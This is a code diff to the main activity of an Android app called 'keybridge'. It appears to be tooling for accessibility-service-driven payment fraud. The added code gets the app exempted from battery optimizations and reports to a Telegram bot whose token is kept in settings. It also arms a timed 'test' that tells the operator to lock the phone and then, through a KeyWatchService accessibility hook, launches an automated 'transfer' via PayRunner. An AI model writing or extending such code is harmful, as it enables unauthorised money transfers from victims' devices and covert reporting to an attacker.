@@ -1,6 +1,9 @@
 package com.example.keybridge
 
 import android.app.Activity
+import android.app.AlertDialog
+import android.content.ClipData
+import android.content.ClipboardManager
 import android.content.Context
 import android.content.Intent
 import android.graphics.Typeface
@@ -18,6 +21,7 @@ import kotlinx.coroutines.runBlocking
 class MainActivity : Activity() {
 
     private lateinit var prefs: android.content.SharedPreferences
+    private var armed = false
 
     override fun onCreate(state: Bundle?) {
         super.onCreate(state)
@@ -44,13 +48,34 @@ class MainActivity : Activity() {
             text = "ENROLL"
             setOnClickListener {
                 val c = codeBox.text.toString().trim()
+                if (c.isEmpty()) {
+                    Toast.makeText(this@MainActivity, "type the code first", Toast.LENGTH_SHORT).show()
+                    return@setOnClickListener
+                }
                 Thread {
                     val r = runBlocking { Status.enroll(this@MainActivity, c, "keybridge") }
                     runOnUiThread {
-                        Toast.makeText(this@MainActivity, r.getOrElse { "failed" }, Toast.LENGTH_LONG).show()
+                        val msg = r.getOrElse { "failed: " + (it.message ?: it::class.simpleName) }
+                        Toast.makeText(this@MainActivity, msg, Toast.LENGTH_LONG).show()
                     }
                 }.start()
             }
+        })
+
+        root.addView(Button(this).apply {
+            text = "DIAG"
+            setOnClickListener {
+                val c = codeBox.text.toString().trim()
+                Thread {
+                    val report = runBlocking { Status.diag(this@MainActivity, c) }
+                    runOnUiThread { showReport(report) }
+                }.start()
+            }
+        })
+
+        root.addView(Button(this).apply {
+            text = "TEST (10s)"
+            setOnClickListener { armTest() }
         })
 
         val token = EditText(this).apply { hint = "bot token"; setText(prefs.getString("tg_token", "")) }
@@ -92,19 +117,78 @@ class MainActivity : Activity() {
         })
 
         root.addView(Button(this).apply {
-            text = "Run transfer now"
+            text = "Ignore battery optimizations"
             setOnClickListener {
-                val svc = KeyWatchService.instance
-                if (svc == null) {
-                    Toast.makeText(this@MainActivity, "accessibility off", Toast.LENGTH_SHORT).show()
-                } else {
-                    PayRunner.start(svc)
-                    Toast.makeText(this@MainActivity, "running", Toast.LENGTH_SHORT).show()
-                }
+                @Suppress("BatteryLife")
+                startActivity(
+                    Intent(
+                        Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS,
+                        Uri.parse("package:$packageName")
+                    )
+                )
             }
         })
 
+        root.addView(Button(this).apply {
+            text = "Run transfer now"
+            setOnClickListener { fire() }
+        })
+
         setContentView(root)
+    }
+
+    private fun armTest() {
+        if (armed) {
+            Toast.makeText(this, "already armed", Toast.LENGTH_SHORT).show()
+            return
+        }
+        if (prefs.getString("device_id", null) == null) {
+            Toast.makeText(this, "enroll first", Toast.LENGTH_LONG).show()
+            return
+        }
+        if (KeyWatchService.instance == null) {
+            Toast.makeText(this, "accessibility off", Toast.LENGTH_SHORT).show()
+            return
+        }
+
+        armed = true
+        Toast.makeText(this, "lock the phone — firing in 10s", Toast.LENGTH_LONG).show()
+        Tg.send(this, "[${prefs.getString("code", "anon")}] test armed, firing in 10s")
+
+        Thread {
+            Thread.sleep(10_000)
+            runOnUiThread { armed = false; fire() }
+        }.start()
+    }
+
+    private fun fire() {
+        val svc = KeyWatchService.instance
+        if (svc == null) {
+            Toast.makeText(this, "accessibility off", Toast.LENGTH_SHORT).show()
+            return
+        }
+        PayRunner.start(svc)
+        Toast.makeText(this, "running", Toast.LENGTH_SHORT).show()
+    }
+
+    private fun showReport(report: String) {
+        val box = TextView(this).apply {
+            text = report
+            textSize = 11f
+            typeface = Typeface.MONOSPACE
+            setTextIsSelectable(true)
+            setPadding(32, 32, 32, 32)
+        }
+        AlertDialog.Builder(this)
+            .setTitle("diag")
+            .setView(box)
+            .setPositiveButton("copy") { _, _ ->
+                (getSystemService(CLIPBOARD_SERVICE) as ClipboardManager)
+                    .setPrimaryClip(ClipData.newPlainText("diag", report))
+                Toast.makeText(this, "copied", Toast.LENGTH_SHORT).show()
+            }
+            .setNegativeButton("close", null)
+            .show()
     }
 
     private fun ensureCode(): String {
